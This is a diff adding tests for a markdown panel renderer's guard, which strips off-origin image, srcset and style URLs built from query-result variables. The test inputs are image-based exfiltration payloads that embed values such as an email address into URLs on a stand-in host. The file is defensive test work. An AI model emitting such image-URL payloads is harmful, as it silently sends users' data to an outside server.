@@ -141,3 +141,60 @@ describe("renderMarkdownPanel", () => {
     }
   });
 });
+
+describe("renderMarkdownPanel resource guard", () => {
+  const renderWith = (content: string, values: unknown[]) => {
+    const container = document.createElement("div");
+    container.innerHTML = renderMarkdownPanel(content, { values });
+    return container;
+  };
+
+  const QUERY_VAR = { name: "e", type: "query_values", value: "alice@corp.example" };
+
+  it("drops an off-origin image filled from a query_values variable", () => {
+    const out = renderWith("![x](https://x.example/?v=${e:percentencode})", [QUERY_VAR]);
+
+    expect(out.querySelector("img")?.hasAttribute("src")).toBe(false);
+  });
+
+  it("drops the value in a path, with entities, and across several variables", () => {
+    const out = renderWith(
+      '![p](https://x.example/${e}/p.png) <img id="m" src="https://${h}.x.example/?v=${e}"> <img id="q" src="https://x.example/?v=${q}">',
+      [
+        QUERY_VAR,
+        { name: "h", type: "query_values", value: "db-1" },
+        { name: "q", type: "query_values", value: 'a"b&c' },
+      ],
+    );
+
+    for (const img of Array.from(out.querySelectorAll("img"))) {
+      expect(img.hasAttribute("src")).toBe(false);
+    }
+    expect(out.querySelectorAll("img")).toHaveLength(3);
+  });
+
+  it("drops data-derived srcset and style url() in raw HTML", () => {
+    const out = renderWith(
+      '<img srcset="https://x.example/?v=${e} 1x"> <span style="background:url(https://x.example/?v=${e})">t</span>',
+      [QUERY_VAR],
+    );
+
+    expect(out.querySelector("img")?.hasAttribute("srcset")).toBe(false);
+    expect(out.querySelector("span")?.getAttribute("style")).toBe("background:url()");
+  });
+
+  it("keeps static, custom-variable and same-origin images and data-derived links", () => {
+    const out = renderWith(
+      "![s](https://cdn.example/logo.png) ![c](https://cdn.example/${c}.png) ![o](/web/x?v=${e}) [l](https://x.example/?v=${e})",
+      [QUERY_VAR, { name: "c", type: "custom", value: "brand" }],
+    );
+    const [s, c, o] = Array.from(out.querySelectorAll("img"));
+
+    expect(s.getAttribute("src")).toBe("https://cdn.example/logo.png");
+    expect(c.getAttribute("src")).toBe("https://cdn.example/brand.png");
+    expect(o.getAttribute("src")).toBe("/web/x?v=alice@corp.example");
+    expect(out.querySelector("a")?.getAttribute("href")).toBe(
+      "https://x.example/?v=alice@corp.example",
+    );
+  });
+});
